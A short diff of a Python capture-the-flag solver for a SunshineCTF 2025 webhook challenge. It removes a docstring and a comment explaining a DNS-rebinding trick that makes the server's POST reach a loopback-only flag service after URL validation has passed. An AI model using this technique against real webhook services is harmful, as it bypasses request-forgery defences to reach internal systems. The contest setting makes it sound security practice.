@@ -1,8 +1,5 @@
 #!/usr/bin/env python3
-"""DNS-rebinding solver for SunshineCTF 2025: Intergalactic Webhook Service."""
-
 import argparse
-
 import requests
 
 
@@ -21,9 +18,6 @@ def main():
     webhook_id = registered.json()["id"]
     print(f"[+] registered {webhook_id} for {webhook_url}")
 
-    # The next lookup resolves the same name to 127.0.0.1.  The target performs
-    # the validation and the POST in separate operations, so the POST reaches
-    # its loopback-only flag service.
     triggered = session.post(f"{target}/trigger", data={"id": webhook_id})
     triggered.raise_for_status()
     result = triggered.json()
